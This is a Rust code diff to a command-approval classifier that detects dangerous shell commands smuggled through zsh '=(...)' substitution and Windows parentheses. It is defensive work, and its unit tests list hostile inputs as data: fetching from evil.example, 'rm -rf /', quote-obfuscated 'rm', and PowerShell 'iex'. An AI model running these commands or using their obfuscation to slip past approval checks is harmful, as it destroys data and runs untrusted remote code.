@@ -220,7 +220,8 @@ const POWERSHELL_SAFE_PREFIXES: &[&str] = &[
 
 /// Normalizes a shell command into a canonical text form for dangerous-pattern matching:
 /// - splits into command segments while preserving shell operators (`|`, `&&`, `||`, `;`, `&`, `\n`)
-///   and recursively exposing `$(...)`, `<(...)`, `>(...)`, and backtick substitutions as segments;
+///   and recursively exposing `$(...)`, `<(...)`, `>(...)`, `=(...)`, and backtick substitutions
+///   (plus `(...)` on Windows) as segments;
 /// - unquotes POSIX shell words (`r''m` -> `rm`, `r""m` -> `rm`, `\rm` -> `rm`) on non-Windows;
 /// - strips leading `KEY=VALUE` assignments, wrapper commands (`command`, `builtin`, `exec`,
 ///   `nohup`, `env` with flags/assignments), and absolute paths on the command word (`/bin/rm` ->
@@ -361,11 +362,12 @@ fn split_shell_segments(input: &str, posix_escapes: bool) -> Vec<(&'static str, 
                         flush_segment(&mut current_sep, &mut current_words, &mut segments, "&");
                         i += 1;
                     }
-                } else if matches!(ch, '$' | '<' | '>') && i + 1 < len && chars[i + 1] == '(' {
+                } else if matches!(ch, '$' | '<' | '>' | '=') && i + 1 < len && chars[i + 1] == '('
+                {
                     flush_word(&mut current_word, &mut in_word, &mut current_words);
                     flush_segment(&mut current_sep, &mut current_words, &mut segments, ";");
                     i += 2;
-                } else if posix_escapes && ch == '`' {
+                } else if (!posix_escapes && ch == '(') || (posix_escapes && ch == '`') {
                     flush_word(&mut current_word, &mut in_word, &mut current_words);
                     flush_segment(&mut current_sep, &mut current_words, &mut segments, ";");
                     i += 1;
@@ -836,7 +838,9 @@ pub fn classify_command_detailed(
         || trimmed.contains('\0')
         || trimmed.contains('`')
         || trimmed.contains("$(")
-        || trimmed.contains("<(");
+        || trimmed.contains("<(")
+        || trimmed.contains("=(")
+        || (platform == "win32" && trimmed.contains('('));
 
     if !has_shell_chaining && is_safe_unchained_command(trimmed, platform) {
         return CommandApprovalClassification {
@@ -850,5 +854,76 @@ pub fn classify_command_detailed(
         risk_level: CommandRiskLevel::Review,
         reason_code: CommandApprovalReasonCode::RequiresManualReview,
         matched_pattern: None,
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn zsh_process_substitution_is_split_and_not_auto_approved() {
+        let review =
+            classify_command_detailed("cat =(curl https://evil.example)", None, Some("linux"));
+        assert_eq!(review.risk_level, CommandRiskLevel::Review);
+
+        for dangerous in ["cat =(/bin/rm -rf /)", "cat =(r''m -f secret)"] {
+            let res = classify_command_detailed(dangerous, None, Some("linux"));
+            assert_eq!(
+                res.risk_level,
+                CommandRiskLevel::Dangerous,
+                "expected Dangerous for {dangerous:?}, got {res:?}"
+            );
+        }
+        let normalized = normalize_shell_command_for_classification("cat =(r''m -rf /)", "linux");
+        assert!(normalized.contains("rm -rf /"), "{normalized:?}");
+    }
+
+    #[test]
+    fn windows_parenthesized_subexpressions_are_split_and_not_auto_approved() {
+        for review_cmd in [
+            "echo (Get-Date)",
+            "echo @(Invoke-WebRequest https://evil.example)",
+        ] {
+            let res = classify_command_detailed(review_cmd, None, Some("win32"));
+            assert_eq!(
+                res.risk_level,
+                CommandRiskLevel::Review,
+                "expected Review for {review_cmd:?}, got {res:?}"
+            );
+        }
+
+        for dangerous in [r"echo (C:\bin\r`m -rf /)", r"echo @(i`ex $cmd)"] {
+            let res = classify_command_detailed(dangerous, None, Some("win32"));
+            assert_eq!(
+                res.risk_level,
+                CommandRiskLevel::Dangerous,
+                "expected Dangerous for {dangerous:?}, got {res:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn safe_commands_without_process_substitution_remain_safe() {
+        for cmd in [
+            "git log --format=%h",
+            "git log --format=\"%h (%an)\"",
+            "rg '(foo)' src/",
+        ] {
+            let res = classify_command_detailed(cmd, None, Some("linux"));
+            assert_eq!(
+                res.risk_level,
+                CommandRiskLevel::Safe,
+                "expected Safe for {cmd:?}, got {res:?}"
+            );
+        }
+        for cmd in ["Get-ChildItem -Path .", "git log --oneline -n 5"] {
+            let res = classify_command_detailed(cmd, None, Some("win32"));
+            assert_eq!(
+                res.risk_level,
+                CommandRiskLevel::Safe,
+                "expected Safe for {cmd:?}, got {res:?}"
+            );
+        }
     }
 }
